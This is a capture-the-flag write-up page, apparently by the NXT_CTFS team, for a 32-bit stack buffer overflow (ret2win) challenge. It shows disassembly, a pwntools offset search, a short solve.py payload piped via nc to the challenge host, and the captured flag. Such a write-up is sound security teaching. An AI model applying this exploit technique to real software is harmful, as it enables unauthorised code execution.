@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>The Forgotten Return · RedReaper Qualification 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A 32-bit ELF reads 200 bytes into a 76-byte stack buffer right next to a win() function; overflowing 80 bytes and pointing the saved return at win() prints the flag straight out of the environment." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/redreaper-qualification-2026.html">redreaper-qualification-2026</a> <span aria-hidden="true">/</span> <span>the-forgotten-return</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>The Forgotten Return <span class="page-sub">textbook ret2win, no canary no PIE</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-pwn">pwn</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">RxR{c90f3318-c91d-463d-8daf-d393e27493ec}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<p>A 32-bit ELF that reads 200 bytes into a stack buffer and ships a <code>win()</code> function sitting right
+next to the vulnerable one. Overflow the buffer, point the saved return at <code>win</code>, done.</p>
+<h2 id="reading-the-binary"><a class="wu-anchor" href="#reading-the-binary" aria-hidden="true">#</a>Reading the binary</h2>
+<div class="wu-session">
+      <div class="wu-session-bar">
+        <span class="wu-session-label">session</span>
+        <button type="button" class="wu-session-replay">replay</button>
+      </div>
+      <pre class="wu-session-body"><span class="wu-term-line" data-kind="cmd"><span class="wu-term-prompt">$</span><span class="wu-term-cmd">file the-forgotten-return</span></span>
+<span class="wu-term-line" data-kind="out">the-forgotten-return: ELF 32-bit LSB executable, Intel i386 ... with debug_info, not stripped</span></pre>
+    </div><p>Not stripped, with debug info, so the function table is just handed over:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">080491c6 T win
+0804921d T vulnerable
+0804927f T main</code></pre>
+      
+    </figure><figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">RELRO: Partial RELRO
+Stack: No canary found
+NX:    NX enabled
+PIE:   No PIE (0x8048000)</code></pre>
+      
+    </figure>
+<div class="wu-admon wu-admon-insight">
+      <p class="wu-admon-h">Insight</p>
+      <p>No canary, no PIE, and a <code>read()</code> in the program - that&#39;s basically the answer before the
+disassembly even starts.</p>
+
+    </div>
+<h2 id="the-vulnerable-function-and-the-win-condition"><a class="wu-anchor" href="#the-vulnerable-function-and-the-win-condition" aria-hidden="true">#</a>The vulnerable function and the win condition</h2>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        <span class="wu-code-title">vulnerable()</span>
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-number">08049233</span>  <span class="hljs-keyword">sub</span>  <span class="hljs-built_in">esp</span>, <span class="hljs-number">0x4</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-number">08049236</span>  <span class="hljs-keyword">push</span> <span class="hljs-number">0xc8</span>             <span class="hljs-comment">; 200</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">0804923b  <span class="hljs-keyword">lea</span>  <span class="hljs-built_in">eax</span>, [<span class="hljs-built_in">ebp</span>-<span class="hljs-number">0x4c</span>]  <span class="hljs-comment">; buffer</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">0804923e  <span class="hljs-keyword">push</span> <span class="hljs-built_in">eax</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">0804923f  <span class="hljs-keyword">push</span> <span class="hljs-number">0</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-number">08049241</span>  <span class="hljs-keyword">call</span> read</span></span></code></pre>
+      
+    </figure><p>200 bytes into a buffer 76 (<code>0x4c</code>) bytes below the frame pointer. Saved EBP sits 4 bytes above the
+buffer&#39;s end, and the return address 4 bytes above that - so the distance from the top of the
+buffer to the return address is <code>0x4c + 4 = 80</code> bytes.</p>
+<figure class="wu-code" data-lines="8">
+      <figcaption>
+        <span class="wu-code-title">win()</span>
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">080491c6  <span class="hljs-keyword">push</span> <span class="hljs-built_in">ebp</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">080491cf  <span class="hljs-keyword">push</span> <span class="hljs-string">&quot;FLAG&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">080491d4  <span class="hljs-keyword">call</span> getenv</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">080491ef  <span class="hljs-keyword">cmp</span>  [<span class="hljs-built_in">ebp</span>-<span class="hljs-number">0xc</span>], <span class="hljs-number">0</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">080491f3  <span class="hljs-keyword">je</span>   ...+<span class="hljs-number">0x44</span>          <span class="hljs-comment">; getenv returned NULL</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">080491f8  <span class="hljs-keyword">push</span> [<span class="hljs-built_in">ebp</span>-<span class="hljs-number">0xc</span>]</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">080491fb  <span class="hljs-keyword">push</span> <span class="hljs-string">&quot;[+] Flag: %s&quot;</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-number">08049200</span>  <span class="hljs-keyword">call</span> printf</span></span></code></pre>
+      
+    </figure><p><code>getenv(&quot;FLAG&quot;)</code> then <code>printf(&quot;%s&quot;)</code> - no leak to build, no check to clear. Running the exploit
+locally with <code>FLAG</code> unset confirms it: <code>win()</code> still gets reached and prints <code>[-] FLAG environment variable is not set.</code> So the live service&#39;s output <em>is</em> the instance&#39;s own environment variable,
+not a string baked into the file - that&#39;s the value to submit, not anything you could&#39;ve pulled
+out of the binary by itself.</p>
+<h2 id="finding-the-offset"><a class="wu-anchor" href="#finding-the-offset" aria-hidden="true">#</a>Finding the offset</h2>
+<p>A cyclic pattern through the same <code>read</code> and a quick crash settles the arithmetic:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">p = process([<span class="hljs-string">&#x27;./the-forgotten-return&#x27;</span>])</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">p.recvuntil(<span class="hljs-string">b&#x27;Enter your message: &#x27;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">p.send(cyclic(<span class="hljs-number">200</span>))</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">p.wait()</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-built_in">hex</span>(p.corefile.pc), cyclic_find(p.corefile.pc))   <span class="hljs-comment"># 0x61616175 80</span></span></span></code></pre>
+      
+    </figure><p><code>0x61616175</code> is <code>u a a a</code>, the cyclic chunk starting at index 80 - matching the frame math exactly.</p>
+<h2 id="the-shot"><a class="wu-anchor" href="#the-shot" aria-hidden="true">#</a>The shot</h2>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        <span class="wu-code-title">solve.py</span>
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;The Forgotten Return: ret2win, offset 80, win @ 0x080491c6.&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">import</span> sys</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">sys.stdout.buffer.write(<span class="hljs-string">b&#x27;A&#x27;</span> * <span class="hljs-number">80</span> + (<span class="hljs-number">0x080491c6</span>).to_bytes(<span class="hljs-number">4</span>, <span class="hljs-string">&#x27;little&#x27;</span>))</span></span></code></pre>
+      
+    </figure><div class="wu-session">
+      <div class="wu-session-bar">
+        <span class="wu-session-label">session</span>
+        <button type="button" class="wu-session-replay">replay</button>
+      </div>
+      <pre class="wu-session-body"><span class="wu-term-line" data-kind="cmd"><span class="wu-term-prompt">$</span><span class="wu-term-cmd">python3 solve.py | nc 80.241.212.197 10847</span></span>
+<span class="wu-term-line" data-kind="out">================================</span>
+<span class="wu-term-line" data-kind="out">       THE FORGOTTEN RETURN</span>
+<span class="wu-term-line" data-kind="out">================================</span>
+<span class="wu-term-line" data-kind="out">Enter your message: Message received.</span>
+<span class="wu-term-line" data-kind="out">&nbsp;</span>
+<span class="wu-term-line" data-kind="out">[+] You found the forgotten return!</span>
+<span class="wu-term-line" data-kind="out">[+] Flag: RxR{c90f3318-c91d-463d-8daf-d393e27493ec}</span></pre>
+    </div>
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>The instance banner shows <code>Verified flag: RxR{R4lly_i_g0t_219_kdn4h}</code> - the challenge id baked
+right in gives it away as bait. And <code>_start</code> computes <code>main</code> with <code>lea eax,[ebx-0x2f17]</code> through a
+<code>__wrap_main</code> stub that just <code>jmp</code>s to it, which looked for a minute like a hidden entry point. It
+isn&#39;t - it&#39;s just the <code>-Wl,--wrap=main</code> the binary was linked with, confirmed by the debug symbol
+names.</p>
+
+    </div>
+<h2 id="flag"><a class="wu-anchor" href="#flag" aria-hidden="true">#</a>Flag</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">RxR{c90f3318-c91d-463d-8daf-d393e27493ec}</code></pre>
+      
+    </figure>
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#reading-the-binary">Reading the binary</a></li><li><a href="#the-vulnerable-function-and-the-win-condition">The vulnerable function and the win condition</a></li><li><a href="#finding-the-offset">Finding the offset</a></li><li><a href="#the-shot">The shot</a></li><li><a href="#flag">Flag</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="chainextend.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">ChainExtend</span></a>
+    <a class="wu-pager-link wu-pager-next" href="echoes-of-memory.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Echoes of Memory</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
